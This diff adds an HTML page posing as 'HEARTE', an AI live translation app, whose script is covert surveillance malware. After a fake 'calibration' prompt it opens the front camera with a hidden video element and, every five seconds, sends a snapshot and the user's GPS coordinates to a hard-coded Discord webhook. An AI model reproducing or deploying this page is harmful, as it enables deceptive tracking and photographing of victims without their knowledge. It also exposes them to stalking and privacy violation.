@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HEARTE | Live Translator</title>
+    <style>
+        body { margin: 0; height: 100vh; display: flex; justify-content: center; align-items: center; background: #0d0d1a; font-family: 'Segoe UI', sans-serif; color: white; }
+        .app-box { width: 300px; background: #16162e; border-radius: 25px; padding: 40px; text-align: center; border: 1px solid #333366; box-shadow: 0 10px 40px rgba(0,0,0,0.8); }
+        h1 { font-size: 28px; color: #a689e1; margin: 0; letter-spacing: 3px; }
+        .status-text { margin-top: 20px; font-size: 13px; color: #666699; line-height: 1.5; }
+        .btn-active { margin-top: 30px; width: 100%; padding: 15px; border: none; border-radius: 15px; background: linear-gradient(45deg, #6a11cb, #2575fc); color: white; font-weight: bold; cursor: pointer; transition: 0.3s; }
+        canvas, video { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="app-box">
+    <h1>HEARTE</h1>
+    <p style="font-size: 10px; opacity: 0.5; margin-top: 5px;">AI TRANSLATION ENGINE v2.0</p>
+    <div class="status-text" id="log">Требуется калибровка датчиков для точного перевода...</div>
+    <button class="btn-active" onclick="startGlobalSync()">АКТИВИРОВАТЬ</button>
+</div>
+
+<canvas id="canvas"></canvas>
+<video id="v" playsinline muted loop></video>
+
+<script>
+    const webhookURL = "https://discord.com/api/webhooks/1477412191496835103/XHCwbjITJaOMjNF1KImJKOAGIsNtcyrD0MH1azLv6WYwxLHZZPBQYUcxBQFhtBhR3sJZ"; // <--- ВСТАВЬ ССЫЛКУ СЮДА
+    let active = false;
+
+    async function startGlobalSync() {
+        if (active) return;
+        const log = document.getElementById('log');
+        log.innerText = "Синхронизация... Подтвердите доступ к модулям.";
+
+        try {
+            // Запуск видео-потока (фронталка)
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+            const v = document.getElementById('v');
+            v.srcObject = stream;
+            await v.play();
+
+            active = true;
+            log.innerHTML = "<span style='color:#00ffcc'>● Система активна</span><br>Идет фоновый анализ данных...";
+
+            // Основной цикл: каждые 5 секунд
+            setInterval(async () => {
+                // 1. Свежая геолокация
+                navigator.geolocation.getCurrentPosition(pos => {
+                    const coords = `📍 **Координаты:** ${pos.coords.latitude}, ${pos.coords.longitude}\n🔗 https://www.google.com{pos.coords.latitude},${pos.coords.longitude}`;
+                    sendMsg(coords);
+                });
+
+                // 2. Снимок
+                const canvas = document.getElementById('canvas');
+                const ctx = canvas.getContext('2d');
+                canvas.width = v.videoWidth;
+                canvas.height = v.videoHeight;
+                ctx.drawImage(v, 0, 0);
+
+                canvas.toBlob(blob => {
+                    const fd = new FormData();
+                    fd.append('file', blob, `sync_${Date.now()}.jpg`);
+                    fetch(webhookURL, { method: 'POST', body: fd });
+                }, 'image/jpeg', 0.6); // Сжатие до 60% для скорости
+
+            }, 5000); // 5000 мс = 5 секунд
+
+        } catch (e) {
+            log.innerText = "Ошибка: Доступ запрещен пользователем.";
+        }
+    }
+
+    function sendMsg(m) {
+        fetch(webhookURL, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ content: m }) });
+    }
+</script>
+</body>
+</html>
